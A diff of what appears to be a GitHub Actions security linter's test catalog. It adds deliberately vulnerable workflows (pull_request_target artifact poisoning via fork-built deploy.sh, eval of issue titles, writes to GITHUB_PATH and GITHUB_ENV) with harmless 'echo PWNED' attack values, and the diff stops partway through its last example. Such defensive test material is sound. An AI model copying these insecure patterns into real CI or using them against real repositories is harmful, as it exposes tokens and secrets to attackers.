@@ -16629,6 +16629,67 @@
             - name: Install dependencies (pnpm)
               run: pnpm i
       ```
+    - .github/workflows/labeled.yml (workflow, true-positive)
+      ```yaml
+      # situation: labeler.yml runs actions/labeler on pull_request_target with a
+      #   personal access token; the configuration .github/labeler.yml adds the
+      #   label safe-to-test to a pull request that changes a file under site/;
+      #   labeled.yml runs on pull_request_target on labeled, and when the label is
+      #   safe-to-test, the job build checks out the head of the pull request, runs
+      #   npm ci and npm run build, and uploads dist, and the job deploy, which
+      #   needs build, downloads dist and runs ./dist/deploy.sh.
+      # reason: actions/labeler adds the label safe-to-test to the pull request of
+      #   the attacker, so no person approves the labeled run, and the job deploy
+      #   runs the deploy.sh that the code of the pull request wrote in the run of
+      #   the job build.
+      # attack-value: the file dist/deploy.sh in the artifact dist of the job build = "#!/bin/sh\necho PWNED\n"
+      # attack-run-behavior: the attacker opens a pull request from a fork that
+      #   changes a file under site/ and whose build writes dist/deploy.sh;
+      #   actions/labeler adds the label safe-to-test, which starts labeled.yml;
+      #   the job build uploads dist, and the job deploy downloads dist and runs
+      #   ./dist/deploy.sh, which prints PWNED.
+      on:
+        pull_request_target:
+          types: [labeled]
+      jobs:
+        build:
+          if: github.event.label.name == 'safe-to-test'
+          runs-on: ubuntu-latest
+          steps:
+            - uses: actions/checkout@v4.2.2
+              with:
+                ref: ${{ github.event.pull_request.head.sha }}
+            - run: npm ci && npm run build
+            - uses: actions/upload-artifact@v4
+              with: {name: dist, path: dist}
+        deploy:
+          needs: build
+          if: github.event.label.name == 'safe-to-test'
+          runs-on: ubuntu-latest
+          steps:
+            - uses: actions/download-artifact@v4
+              with: {name: dist}
+            - run: ./dist/deploy.sh
+      ```
+      - finding on: .github/workflows/labeled.yml
+      - .github/labeler.yml (repo-file)
+        ```yaml
+        safe-to-test:
+          - changed-files:
+              - any-glob-to-any-file: 'site/**'
+        ```
+      - .github/workflows/labeler.yml (workflow)
+        ```yaml
+        on: pull_request_target
+        permissions: {}
+        jobs:
+          label:
+            runs-on: ubuntu-latest
+            steps:
+              - uses: actions/labeler@v5
+                with:
+                  repo-token: ${{ secrets.LABELER_PAT }}
+        ```
     - executed.no-caller.action.yml (action-metadata, true-positive)
       ```yaml
       # situation: a composite action with no caller among the files that the
@@ -16752,6 +16813,133 @@
               with:
                 name: out
             - run: bash build.sh
+      ```
+    - .github/workflows/caller.yml (workflow, true-positive)
+      ```yaml
+      # situation: on pull_request_target, the job build calls the reusable
+      #   workflow build.yml of the repository, whose job checks out and builds
+      #   the pull request's head and uploads dist; the job deploy, which needs
+      #   build, downloads dist and runs ./dist/deploy.sh.
+      # reason: an artifact that the called workflow uploads is an artifact of the
+      #   caller's run, which the job deploy downloads by its name, so the files
+      #   that the pull request's build made decide the code that deploy runs
+      #   with the base repository's token and secrets.
+      # attack-value: the file package.json in the pull request's head = "{\"scripts\":{\"build\":\"mkdir -p dist && echo 'echo PWNED' > dist/deploy.sh\"}}"
+      # attack-run-behavior: the called workflow checks out the fork's head, npm
+      #   run build writes dist/deploy.sh, the upload takes dist, the job deploy
+      #   downloads dist, and ./dist/deploy.sh prints PWNED, with the base
+      #   repository's token and secrets.
+      on: pull_request_target
+      jobs:
+        build:
+          uses: ./.github/workflows/build.yml
+        deploy:
+          needs: build
+          runs-on: ubuntu-latest
+          steps:
+            - uses: actions/download-artifact@v4
+              with: {name: dist}
+            - run: ./dist/deploy.sh
+      ```
+      - finding on: .github/workflows/caller.yml
+      - .github/workflows/build.yml (workflow)
+        ```yaml
+        on: workflow_call
+        jobs:
+          build:
+            runs-on: ubuntu-latest
+            steps:
+              - uses: actions/checkout@v4.2.2
+                with:
+                  ref: ${{ github.event.pull_request.head.sha }}
+              - run: npm ci && npm run build
+              - uses: actions/upload-artifact@v4
+                with: {name: dist, path: dist}
+        ```
+    - .github/workflows/composite-caller.yml (workflow, true-positive)
+      ```yaml
+      # situation: on pull_request_target, the job build checks out and builds the
+      #   pull request's head and runs the composite action .github/actions/build
+      #   of the repository, whose step uploads dist; the job deploy, which needs
+      #   build, downloads dist and runs ./dist/deploy.sh.
+      # reason: the steps of a composite action run as a step of the job, so the
+      #   upload is one of the job build, and the files that the pull request's
+      #   build made decide the code that deploy runs with the base repository's
+      #   token and secrets.
+      # attack-value: the file package.json in the pull request's head = "{\"scripts\":{\"build\":\"mkdir -p dist && echo 'echo PWNED' > dist/deploy.sh\"}}"
+      # attack-run-behavior: the job build checks out the fork's head, npm run
+      #   build writes dist/deploy.sh, the step of the composite action uploads
+      #   dist, the job deploy downloads dist, and ./dist/deploy.sh prints PWNED,
+      #   with the base repository's token and secrets.
+      on: pull_request_target
+      jobs:
+        build:
+          runs-on: ubuntu-latest
+          steps:
+            - uses: actions/checkout@v4.2.2
+              with:
+                ref: ${{ github.event.pull_request.head.sha }}
+            - run: npm ci && npm run build
+            - uses: ./.github/actions/build
+        deploy:
+          needs: build
+          runs-on: ubuntu-latest
+          steps:
+            - uses: actions/download-artifact@v4
+              with: {name: dist}
+            - run: ./dist/deploy.sh
+      ```
+      - finding on: .github/workflows/composite-caller.yml
+      - .github/actions/build/action.yml (action-metadata)
+        ```yaml
+        name: build
+        description: uploads the build
+        runs:
+          using: composite
+          steps:
+            - uses: actions/upload-artifact@v4
+              with: {name: dist, path: dist}
+        ```
+    - executed.same-run-merge.yml (workflow, true-positive)
+      ```yaml
+      # situation: on pull_request_target, the job build checks out and builds the
+      #   pull request's head and uploads part-1; the job merge, which needs build,
+      #   merges the artifacts part-* into dist with actions/upload-artifact/merge;
+      #   the job deploy, which needs merge, downloads dist and runs ./dist/deploy.sh.
+      # reason: the merge downloads the artifact that the build of the pull
+      #   request's code made and uploads its files again as dist, so the files
+      #   that the download puts decide the code that deploy runs with the base
+      #   repository's token and secrets.
+      # attack-value: the file package.json in the pull request's head = "{\"scripts\":{\"build\":\"mkdir -p dist && echo 'echo PWNED' > dist/deploy.sh\"}}"
+      # attack-run-behavior: the job build checks out the fork's head, and npm run
+      #   build writes dist/deploy.sh; the upload takes dist as part-1, the merge
+      #   uploads it again as dist, the job deploy downloads dist, and
+      #   ./dist/deploy.sh prints PWNED, with the base repository's token and
+      #   secrets.
+      on: pull_request_target
+      jobs:
+        build:
+          runs-on: ubuntu-latest
+          steps:
+            - uses: actions/checkout@v4.2.2
+              with:
+                ref: ${{ github.event.pull_request.head.sha }}
+            - run: npm ci && npm run build
+            - uses: actions/upload-artifact@v4
+              with: {name: part-1, path: dist}
+        merge:
+          needs: build
+          runs-on: ubuntu-latest
+          steps:
+            - uses: actions/upload-artifact/merge@v4
+              with: {name: dist, pattern: part-*}
+        deploy:
+          needs: merge
+          runs-on: ubuntu-latest
+          steps:
+            - uses: actions/download-artifact@v4
+              with: {name: dist}
+            - run: ./dist/deploy.sh
       ```
     - executed.same-run.yml (workflow, true-positive)
       ```yaml
@@ -17256,72 +17444,6 @@
         call:
           uses: ./.github/workflows/called.yml
       ```
-- labeler-same-run: a job on pull_request_target with the activity type labeled that downloads and runs an artifact that another job of the same run uploads after the other job checks out the code of the pull request, where the if of each job requires a label that actions/labeler adds to the pull request of the attacker. The rule reads an upload of the same run only from a job that no label and no environment approves, and does not read whether actions/labeler adds the label that the job that uploads requires. untrusted-checkout reports the checkout of the job that uploads.
-  - finding kinds: artifact-poisoning.executed, artifact-poisoning.download
-  - disposition: todo (needs: same-file)
-  - example: .github/workflows/labeled.yml (workflow, undetected)
-    ```yaml
-    # situation: labeler.yml runs actions/labeler on pull_request_target with a
-    #   personal access token; the configuration .github/labeler.yml adds the
-    #   label safe-to-test to a pull request that changes a file under site/;
-    #   labeled.yml runs on pull_request_target on labeled, and when the label is
-    #   safe-to-test, the job build checks out the head of the pull request, runs
-    #   npm ci and npm run build, and uploads dist, and the job deploy, which
-    #   needs build, downloads dist and runs ./dist/deploy.sh.
-    # reason: actions/labeler adds the label safe-to-test to the pull request of
-    #   the attacker, so no person approves the labeled run, and the job deploy
-    #   runs the deploy.sh that the code of the pull request wrote in the run of
-    #   the job build.
-    # cause: the rule reads an upload of the same run only from a job that no
-    #   label and no environment approves, and does not read whether
-    #   actions/labeler adds the label that the job build requires.
-    # attack-value: the file dist/deploy.sh in the artifact dist of the job build = "#!/bin/sh\necho PWNED\n"
-    # attack-run-behavior: the attacker opens a pull request from a fork that
-    #   changes a file under site/ and whose build writes dist/deploy.sh;
-    #   actions/labeler adds the label safe-to-test, which starts labeled.yml;
-    #   the job build uploads dist, and the job deploy downloads dist and runs
-    #   ./dist/deploy.sh, which prints PWNED.
-    on:
-      pull_request_target:
-        types: [labeled]
-    jobs:
-      build:
-        if: github.event.label.name == 'safe-to-test'
-        runs-on: ubuntu-latest
-        steps:
-          - uses: actions/checkout@v4.2.2
-            with:
-              ref: ${{ github.event.pull_request.head.sha }}
-          - run: npm ci && npm run build
-          - uses: actions/upload-artifact@v4
-            with: {name: dist, path: dist}
-      deploy:
-        needs: build
-        if: github.event.label.name == 'safe-to-test'
-        runs-on: ubuntu-latest
-        steps:
-          - uses: actions/download-artifact@v4
-            with: {name: dist}
-          - run: ./dist/deploy.sh
-    ```
-    - .github/labeler.yml (repo-file)
-      ```yaml
-      safe-to-test:
-        - changed-files:
-            - any-glob-to-any-file: 'site/**'
-      ```
-    - .github/workflows/labeler.yml (workflow)
-      ```yaml
-      on: pull_request_target
-      permissions: {}
-      jobs:
-        label:
-          runs-on: ubuntu-latest
-          steps:
-            - uses: actions/labeler@v5
-              with:
-                repo-token: ${{ secrets.LABELER_PAT }}
-      ```
 - run-command: an artifact downloaded by a command of a run: gh run download, gh api …/zip, curl
   - finding kinds: artifact-poisoning.executed, artifact-poisoning.download
   - disposition: todo (needs: same-file)
@@ -17554,7 +17676,7 @@
               token: ${{ github.token }}
           - run: git push origin HEAD:${{ steps.check.outputs.head-ref }}
     ```
-- same-run-pr-code: an artifact of the current run that another job made from a pull request's code that the other job checked out, where the job that downloads does not list the job that uploads in its needs, directly or through other jobs, or where an approval admits the job that uploads; also an upload that the rule does not read as such: an upload in a reusable workflow that a job of the workflow calls, an upload inside a composite action that a step uses, and actions/upload-artifact/merge, which uploads again the artifacts of other jobs under a new name. The rule reads such an upload only when the job of the download lists the job of the upload in needs, directly or through other jobs, no approval admits the job of the upload, and a step of that job uses actions/upload-artifact itself
+- same-run-pr-code: an artifact of the current run that another job made from a pull request's code that the other job checked out, where the job that downloads does not list the job that uploads in its needs, directly or through other jobs, or where an approval admits the job that uploads; also an upload that the rule does not read as such: an upload in a reusable workflow of another repository, an upload inside a composite action of another repository that a step uses, and an upload inside a composite action that another composite action uses. The rule reads such an upload when the job of the download lists the job of the upload in needs, directly or through other jobs, no approval admits the job of the upload, and the job uploads with actions/upload-artifact, with a composite action of the inputs whose steps use it, or by calling a reusable workflow of the inputs that does, or the job uses actions/upload-artifact/merge on such an artifact
   - finding kinds: artifact-poisoning.executed, artifact-poisoning.download
   - disposition: todo (needs: same-file)
   - example: same-run-pr-code.yml (workflow, undetected)
@@ -18625,6 +18747,121 @@
           uses: ./.github/workflows/label-reusable.yml
           secrets: inherit
       ```
+- same-run-upload-unknown: a download of the current run in one of these forms: the job of the download needs, directly or through other jobs, a job that calls a ./ reusable workflow that is not among the inputs, a job that calls a ./ reusable workflow in a workflow where the rule ends the reading of the calls early, because the calls of reusable workflows give more than 100000 uploads, a job that checks out the code of a pull request and then uses a ./ action that is not among the inputs, a job that uses actions/upload-artifact/merge with a pattern (or a with) that is a \${{ }} or with a pattern that the rule does not read, or a job that uses actions/upload-artifact/merge in a workflow where the rule ends the analysis of the merge steps early, because the analysis of the merge steps needs more than 100000 comparisons of an upload with a merge step; or the download is by actions/download-artifact with a pattern that the rule does not read, and a job that the job of the download needs uploads the code of a pull request. In both forms, whether the downloaded artifact holds the code of a pull request is not known. A pattern that the rule does not read is a pattern with an extglob inside an extglob, such as part-+(@(1|2)); a \* that has an extglob on one side and, on the other side, the start of the pattern, the end of the pattern, or another extglob, such as @(part)\*; braces together with a \\ escape, such as {a,b}\\-x; braces that expand to more than 100000 names; a POSIX character class, such as part-&#91;&#91;:digit:]]; or a pattern whose match takes more steps than the rule allows
+  - disposition: todo (needs: repo-file)
+  - example: same-run-upload-unknown.yml (workflow, inconclusive)
+    ```yaml
+    # situation: on pull_request_target, the job build checks out and builds the
+    #   pull request's head and uploads part-1; the job merge merges the
+    #   artifacts that the variable P names into dist; the job deploy downloads
+    #   dist and runs ./dist/deploy.sh.
+    # reason: the pattern of actions/upload-artifact/merge is a variable, so
+    #   whether dist holds the artifact of the pull request's build is not known
+    #   from the workflow.
+    # attack-value: the file package.json in the pull request's head = "{\"scripts\":{\"build\":\"mkdir -p dist && echo 'echo PWNED' > dist/deploy.sh\"}}"
+    # attack-run-behavior: when the variable P is part-*, the merge uploads the
+    #   build of the fork's head again as dist, the job deploy downloads dist,
+    #   and ./dist/deploy.sh prints PWNED, with the base repository's token and
+    #   secrets.
+    on: pull_request_target
+    jobs:
+      build:
+        runs-on: ubuntu-latest
+        steps:
+          - uses: actions/checkout@v4.2.2
+            with:
+              ref: ${{ github.event.pull_request.head.sha }}
+          - run: npm ci && npm run build
+          - uses: actions/upload-artifact@v4
+            with: {name: part-1, path: dist}
+      merge:
+        needs: build
+        runs-on: ubuntu-latest
+        steps:
+          - uses: actions/upload-artifact/merge@v4
+            with: {name: dist, pattern: '${{ vars.P }}'}
+      deploy:
+        needs: merge
+        runs-on: ubuntu-latest
+        steps:
+          - uses: actions/download-artifact@v4
+            with: {name: dist}
+          - run: ./dist/deploy.sh
+    ```
+  - example: same-run-upload-unknown.unread-download-pattern.yml (workflow, inconclusive)
+    ```yaml
+    # situation: on pull_request_target, the job build checks out and builds the
+    #   pull request's head and uploads part-1; the job deploy, which needs
+    #   build, downloads the artifacts that the pattern part-+(@(1|2)) names
+    #   and runs ./part-1/deploy.sh.
+    # reason: the pattern has an extglob inside an extglob, which the rule does
+    #   not read, so whether the download takes part-1, and whether
+    #   ./part-1/deploy.sh is the pull request's build, is not known from the
+    #   workflow.
+    # attack-value: the file package.json in the pull request's head = "{\"scripts\":{\"build\":\"mkdir -p dist && echo 'echo PWNED' > dist/deploy.sh\"}}"
+    # attack-run-behavior: when the pattern matches part-1, the job deploy
+    #   downloads the fork's build into part-1, and ./part-1/deploy.sh prints
+    #   PWNED, with the base repository's token and secrets.
+    on: pull_request_target
+    jobs:
+      build:
+        runs-on: ubuntu-latest
+        steps:
+          - uses: actions/checkout@v4.2.2
+            with:
+              ref: ${{ github.event.pull_request.head.sha }}
+          - run: npm ci && npm run build
+          - uses: actions/upload-artifact@v4
+            with: {name: part-1, path: dist}
+      deploy:
+        needs: build
+        runs-on: ubuntu-latest
+        steps:
+          - uses: actions/download-artifact@v4
+            with: {pattern: 'part-+(@(1|2))'}
+          - run: ./part-1/deploy.sh
+    ```
+  - example: same-run-upload-unknown.unread-pattern.yml (workflow, inconclusive)
+    ```yaml
+    # situation: on pull_request_target, the job build checks out and builds the
+    #   pull request's head and uploads part-1; the job merge merges the
+    #   artifacts that the pattern part-@(1|2)* names into dist; the job deploy
+    #   downloads dist and runs ./dist/deploy.sh.
+    # reason: in the pattern, a * follows an extglob at the end of the pattern,
+    #   which versions of minimatch read differently (minimatch 9.0.3 requires
+    #   one or more characters for the *, and minimatch 10.2.4 does not), so
+    #   whether the merge takes part-1, and whether dist holds the pull
+    #   request's build, is not known from the workflow.
+    # attack-value: the file package.json in the pull request's head = "{\"scripts\":{\"build\":\"mkdir -p dist && echo 'echo PWNED' > dist/deploy.sh\"}}"
+    # attack-run-behavior: with actions/upload-artifact/merge v7 (minimatch
+    #   10.2.4), the merge takes part-1 and uploads the build of the fork's head
+    #   again as dist, the job deploy downloads dist, and ./dist/deploy.sh
+    #   prints PWNED, with the base repository's token and secrets.
+    on: pull_request_target
+    jobs:
+      build:
+        runs-on: ubuntu-latest
+        steps:
+          - uses: actions/checkout@v4.2.2
+            with:
+              ref: ${{ github.event.pull_request.head.sha }}
+          - run: npm ci && npm run build
+          - uses: actions/upload-artifact@v4
+            with: {name: part-1, path: dist}
+      merge:
+        needs: build
+        runs-on: ubuntu-latest
+        steps:
+          - uses: actions/upload-artifact/merge@v7
+            with: {name: dist, pattern: 'part-@(1|2)*'}
+      deploy:
+        needs: merge
+        runs-on: ubuntu-latest
+        steps:
+          - uses: actions/download-artifact@v4
+            with: {name: dist}
+          - run: ./dist/deploy.sh
+    ```
 - input-dispatch: a download whose token, run-id, repository, run_id or repo has a \${{ }} that refers to an input of workflow_dispatch (inputs, github.event.inputs), alone or with other values: whoever dispatches the workflow chooses the value of the input. A credential whose only write access is to the permission Actions can dispatch the workflow, and the credential premise keeps the holder of such a credential as a possible attacker; the linter does not know whether such a credential exists or who holds it. The rule reports the value in a job with an environment that has required reviewers too, where a required reviewer of the environment can stop the run
   - disposition: limitation (decided by: dispatcher)
   - example: input-dispatch.yml (workflow, inconclusive)
@@ -28748,6 +28985,31 @@
               run: eval "echo $ISSUE_TITLE"
       ```
   - true negatives:
+    - env-variable.declared-name.yml (workflow, true-negative)
+      ```yaml
+      # situation: on issues opened, a step passes the issue's title in the
+      #   environment variable TITLE, sets n to the name TITLE, assigns a fixed
+      #   command to the variable that n names with declare, and runs TITLE with
+      #   eval.
+      # reason: n holds one literal name when declare runs, and bash assigns the
+      #   fixed command to TITLE, so TITLE holds the fixed command when eval runs,
+      #   and the title of the issue does not run.
+      # attack-value: github.event.issue.title = "echo PWNED"
+      # attack-run-behavior: eval runs the fixed command, which prints "safe".
+      on:
+        issues:
+          types: [opened]
+      jobs:
+        a:
+          runs-on: ubuntu-latest
+          steps:
+            - env:
+                TITLE: ${{ github.event.issue.title }}
+              run: |
+                n=TITLE
+                declare "$n=echo safe"
+                eval "$TITLE"
+      ```
     - env-variable.git-config-data.yml (workflow, true-negative)
       ```yaml
       # situation: on an opened issue, a step passes the issue's title in the
@@ -29217,7 +29479,8 @@
     #   coproc's array.
     # attack-value: github.event.issue.title = "echo PWNED"
     # attack-run-behavior: the coproc's bash runs echo PWNED, and cat prints
-    #   PWNED from the coproc's output.
+    #   PWNED from the coproc's output through descriptor 5, a copy made before
+    #   the input is closed, because bash unsets the array when the coproc exits.
     on:
       issues:
         types: [opened]
@@ -29229,10 +29492,11 @@
               ISSUE_TITLE: ${{ github.event.issue.title }}
             run: |
               coproc bash
+              exec 5<&"${COPROC[0]}"
               exec 4>&"${COPROC[1]}"
               echo "$ISSUE_TITLE" >&4
               exec 4>&- {COPROC[1]}>&-
-              cat <&"${COPROC[0]}"
+              cat <&5
     ```
 - associative-scope: a variable of env in a subscript of an indexed array whose name a declare, typeset or local command of the script declares associative with -A where the declaration does not hold at the subscript: a declaration inside a function, a declaration after the subscript, a declaration followed by an unset of the name, or a declaration that bash refuses because the name already holds an indexed array (f() { declare -A m; }; m=(1); echo "\${m&#91;\$KEY]}", or echo "\${m&#91;\$KEY]}"; declare -A m, or declare -A m; unset m; m=(1); echo "\${m&#91;\$KEY]}", or m=(1); declare -A m; echo "\${m&#91;\$KEY]}"): the rule reads every name that such a command declares with -A as associative in the whole script, so the rule does not read the subscript as arithmetic. A \${{ }} written in such a subscript gets no fix
   - finding kinds: code-injection.controlled, code-injection.env-variable, code-injection.env-variable-wiki, code-injection.wiki
@@ -31410,18 +31674,19 @@
               true | TITLE="echo safe"
               eval "$TITLE"
     ```
-- name-not-literal: a variable of the env of the step that the script sets again by an assignment whose variable name the script does not write as a literal word (n=TITLE; declare "\$n=echo safe"): bash assigns the word after = to the variable whose name is the value of n, so after the assignment the variable of the env holds the word that the script assigns, and the rule still reads the variable as holding the value of the env of the step
+- name-not-literal: a variable of the env of the step that the script sets again by an assignment whose variable name the script does not write as a literal word, and whose name n does not hold one literal name on every path to it (n=\$(printf TITLE); declare "\$n=echo safe"): bash assigns the word after = to the variable whose name is the value of n, so after the assignment the variable of the env holds the word that the script assigns, and the rule still reads the variable as holding the value of the env of the step
   - finding kinds: code-injection.env-variable
   - disposition: todo (needs: same-file)
   - example: name-not-literal.yml (workflow, false-positive)
     ```yaml
     # situation: on issues opened, a step passes the issue's title in the
-    #   environment variable TITLE, sets n to the name TITLE, assigns a fixed
-    #   command to the variable that n names with declare, and runs TITLE with
-    #   eval.
+    #   environment variable TITLE, sets n to the name TITLE by a command
+    #   substitution, assigns a fixed command to the variable that n names with
+    #   declare, and runs TITLE with eval.
     # reason: bash assigns the fixed command to TITLE, so TITLE holds the fixed
     #   command when eval runs, and the title of the issue does not run.
-    # cause: the variable name of the assignment is not a literal word, so the
+    # cause: the variable name of the assignment is not a literal word, and n
+    #   holds the output of a command substitution, not one literal name, so the
     #   rule reads TITLE as holding the value of the env.
     # attack-value: github.event.issue.title = "echo PWNED"
     # attack-run-behavior: eval runs the fixed command, which prints "safe".
@@ -31435,7 +31700,7 @@
           - env:
               TITLE: ${{ github.event.issue.title }}
             run: |
-              n=TITLE
+              n=$(printf TITLE)
               declare "$n=echo safe"
               eval "$TITLE"
     ```
@@ -32552,6 +32817,29 @@
 
 ### inconclusive
 
+- local-callee-unread: a uses by a ./ path, of a job (a reusable workflow) or of a step of a workflow (a composite action), whose file (the workflow, or the action.yml or action.yaml of the directory) is not among the files the run read: the uses references inside the local callee are not checked; adding the file to the inputs resolves it
+  - disposition: todo (needs: repo-file)
+  - example: local-callee-unread.yml (workflow, inconclusive)
+    ```yaml
+    # situation: on push, a job calls the reusable workflow
+    #   ./.github/workflows/build.yml of the same repository, which is not
+    #   among the files the linter read.
+    # reason: the uses of other repositories inside the reusable workflow are
+    #   in the file that the linter did not read, so whether they name a full
+    #   commit SHA is not decided; adding the file to the inputs decides it.
+    # attack: when the reusable workflow has a step with uses: actions/checkout@v4,
+    #   the owner of actions/checkout, or whoever has taken over a token that
+    #   pushes to it, moves the tag v4 to a commit of theirs, as the tags of
+    #   tj-actions/changed-files were moved in 2025.
+    # attack-run-behavior: when the job runs, the runner resolves @v4 to that
+    #   commit, downloads it and runs its action as the step, in the job's
+    #   workspace and environment.
+    on: push
+    permissions: {}
+    jobs:
+      c:
+        uses: ./.github/workflows/build.yml
+    ```
 - archive-substituted: a uses pinned to a full SHA of an action of another repository whose action.yml (or action.yaml) in the archive the runner downloads is unlike its blob (export-subst): placeholders such as %d and %(describe) take the names of refs created after the commit, so the action that runs can change after the pin; a file whose placeholders are only %H does not change, and the rule does not distinguish a file with placeholders of refs from a file whose placeholders are only %H
   - disposition: limitation (decided by: run-time)
   - example: archive-substituted.yml (workflow, inconclusive)
@@ -37481,6 +37769,29 @@
   - attackers: fork-pr-author, issue-author, commenter, merged-commit-author, anyone-who-forks
   - preconditions: runner-reads-path, path-lookup, attacker-executable, attacker-writes, attacker-event, callers-events, app-status-check
   - true positives:
+    - controlled.declared-name.yml (workflow, true-positive)
+      ```yaml
+      # situation: on issues opened, a step sets n to the name out, assigns
+      #   $GITHUB_PATH to the variable that n names with declare, and writes $V to
+      #   "$out".
+      # reason: n holds one literal name when declare runs, and bash assigns
+      #   $GITHUB_PATH to out, so the value goes to $GITHUB_PATH.
+      # attack-value: github.event.issue.title = "/tmp/PWNED"
+      # attack-run-behavior: the value goes to $GITHUB_PATH.
+      on:
+        issues:
+          types: [opened]
+      jobs:
+        a:
+          runs-on: ubuntu-latest
+          steps:
+            - env:
+                V: ${{ github.event.issue.title }}
+              run: |
+                n=out
+                declare "$n=$GITHUB_PATH"
+                echo "$V" >> "$out"
+      ```
     - controlled.default-assignment.yml (workflow, true-positive)
       ```yaml
       # situation: on issues opened, a step sets out to $GITHUB_PATH with the operator
@@ -37614,15 +37925,15 @@
       # situation: a job calls the reusable workflow .github/workflows/w.yml of
       #   the repository example-org/envpath-injection-remote, which the fact
       #   workflow.definition answers with the workflow of the true positive
-      #   controlled (controlled.default-assignment.yml) of the rule, with on:
-      #   workflow_call in place of the on of controlled.default-assignment.yml.
-      #   The job passes its secrets with secrets: inherit. In the true positive,
-      #   on issues opened, a step sets out to $GITHUB_PATH with the operator :=
-      #   of a parameter expansion, and writes $V to "$out".
+      #   controlled (controlled.declared-name.yml) of the rule, with on:
+      #   workflow_call in place of the on of controlled.declared-name.yml. The
+      #   job passes its secrets with secrets: inherit. In the true positive, on
+      #   issues opened, a step sets n to the name out, assigns $GITHUB_PATH to
+      #   the variable that n names with declare, and writes $V to "$out".
       # reason: the jobs of a reusable workflow run on the event that started the
-      #   run of the calling job, so the reason of the true positive holds: bash
-      #   assigns $GITHUB_PATH to out, which is unset, so the value goes to
-      #   $GITHUB_PATH.
+      #   run of the calling job, so the reason of the true positive holds: n
+      #   holds one literal name when declare runs, and bash assigns $GITHUB_PATH
+      #   to out, so the value goes to $GITHUB_PATH.
       # attack-value: github.event.issue.title = "/tmp/PWNED"
       # attack-run-behavior: the value goes to $GITHUB_PATH.
       on:
@@ -38413,17 +38724,18 @@
               true | out=$GITHUB_PATH
               echo "$V" >> "$out"
     ```
-- name-not-literal: an assignment whose variable name the script does not write as a literal word (n=key; declare "\$n=\$X"; or read -r "\$n"): bash assigns the word after = (with declare) or the line that read reads (with read) to the variable whose name is the value of n, and the rule does not read the assignment
+- name-not-literal: an assignment whose variable name the script does not write as a literal word, and whose name n does not hold one literal name on every path to it (n=\$(printf key); declare "\$n=\$X"; or read -r "\$n"): bash assigns the word after = (with declare) or the line that read reads (with read) to the variable whose name is the value of n, and the rule does not read the assignment
   - finding kinds: envpath-injection.controlled, envpath-injection.wiki
   - disposition: todo (needs: same-file)
   - example: name-not-literal.yml (workflow, undetected)
     ```yaml
-    # situation: on issues opened, a step sets n to the name out, assigns
-    #   $GITHUB_PATH to the variable that n names with declare, and writes
-    #   $V to "$out".
-    # reason: a todo (the same file): bash assigns $GITHUB_PATH to out, so
-    #   the value goes to $GITHUB_PATH.
-    # cause: the variable name of the assignment is not a literal word, so the
+    # situation: on issues opened, a step sets n to the name out by a command
+    #   substitution, assigns $GITHUB_PATH to the variable that n names with
+    #   declare, and writes $V to "$out".
+    # reason: a todo (the same file): bash assigns $GITHUB_PATH to out, so the
+    #   value goes to $GITHUB_PATH.
+    # cause: the variable name of the assignment is not a literal word, and n
+    #   holds the output of a command substitution, not one literal name, so the
     #   rule does not read the assignment.
     # attack-value: github.event.issue.title = "/tmp/PWNED"
     # attack-run-behavior: the value goes to $GITHUB_PATH.
@@ -38437,7 +38749,7 @@
           - env:
               V: ${{ github.event.issue.title }}
             run: |
-              n=out
+              n=$(printf out)
               declare "$n=$GITHUB_PATH"
               echo "$V" >> "$out"
     ```
@@ -38946,9 +39258,9 @@
     # situation: a job calls the reusable workflow .github/workflows/w.yml of
     #   the repository example-org/envpath-injection-unanswered, whose content
     #   is the workflow of the true positive controlled
-    #   (controlled.default-assignment.yml) of the rule, with on: workflow_call
-    #   in place of the on of controlled.default-assignment.yml. The linter has
-    #   no answer of the fact workflow.definition for the reusable workflow.
+    #   (controlled.declared-name.yml) of the rule, with on: workflow_call in
+    #   place of the on of controlled.declared-name.yml. The linter has no
+    #   answer of the fact workflow.definition for the reusable workflow.
     # reason: a todo (a fact): the jobs of a reusable workflow run on the event
     #   that started the run of the calling job, and the linter does not read
     #   the reusable workflow.
@@ -39437,10 +39749,9 @@
     # situation: a job calls the reusable workflow .github/workflows/w.yml of
     #   the repository example-org/envpath-injection-unknown, whose content is
     #   the workflow of the true positive controlled
-    #   (controlled.default-assignment.yml) of the rule, with on: workflow_call
-    #   in place of the on of controlled.default-assignment.yml. The linter
-    #   asked the fact workflow.definition for the reusable workflow and got no
-    #   answer.
+    #   (controlled.declared-name.yml) of the rule, with on: workflow_call in
+    #   place of the on of controlled.declared-name.yml. The linter asked the
+    #   fact workflow.definition for the reusable workflow and got no answer.
     # reason: what the jobs of the reusable workflow do is in the file that the
     #   linter could not read; whoever changes the uses, such as the author of a
     #   pull request, can name a reusable workflow that the token that the
@@ -40228,6 +40539,29 @@
                 BODY: ${{ github.event.issue.body }}
               run: echo "body=$BODY" >> "$GITHUB_ENV"
       ```
+    - controlled.declared-name.yml (workflow, true-positive)
+      ```yaml
+      # situation: on issues opened, a step sets n to the name out, assigns
+      #   $GITHUB_ENV to the variable that n names with declare, and writes V=$V
+      #   to "$out".
+      # reason: n holds one literal name when declare runs, and bash assigns
+      #   $GITHUB_ENV to out, so the value goes to $GITHUB_ENV.
+      # attack-value: github.event.issue.body = "x\nPWNED=1"
+      # attack-run-behavior: the value goes to $GITHUB_ENV.
+      on:
+        issues:
+          types: [opened]
+      jobs:
+        a:
+          runs-on: ubuntu-latest
+          steps:
+            - env:
+                V: ${{ github.event.issue.body }}
+              run: |
+                n=out
+                declare "$n=$GITHUB_ENV"
+                echo "V=$V" >> "$out"
+      ```
     - controlled.default-assignment.yml (workflow, true-positive)
       ```yaml
       # situation: on issues opened, a step sets out to $GITHUB_ENV with the operator
@@ -40731,6 +41065,30 @@
                 if [ -z "$QUIET" ]; then exec {fd}>>"$GITHUB_ENV"; else exec {fd}>/dev/null; fi
                 exec {fd}>&-
                 echo "V=$V" >&$fd || true
+      ```
+    - controlled.declared-name.yml (workflow, true-negative)
+      ```yaml
+      # situation: on issues opened, a step passes the issue's body in the
+      #   environment variable BODY, sets n to the name VAL, assigns a fixed word
+      #   to the variable that n names with declare, and writes X=$VAL to
+      #   $GITHUB_ENV.
+      # reason: n holds one literal name when declare runs, so bash assigns the
+      #   fixed word to VAL, and VAL holds no value of the env when echo runs.
+      # attack-value: github.event.issue.body = "x\nPWNED=1"
+      # attack-run-behavior: echo appends the one line X=fixed to $GITHUB_ENV.
+      on:
+        issues:
+          types: [opened]
+      jobs:
+        a:
+          runs-on: ubuntu-latest
+          steps:
+            - env:
+                BODY: ${{ github.event.issue.body }}
+              run: |
+                n=VAL
+                declare "$n=fixed"
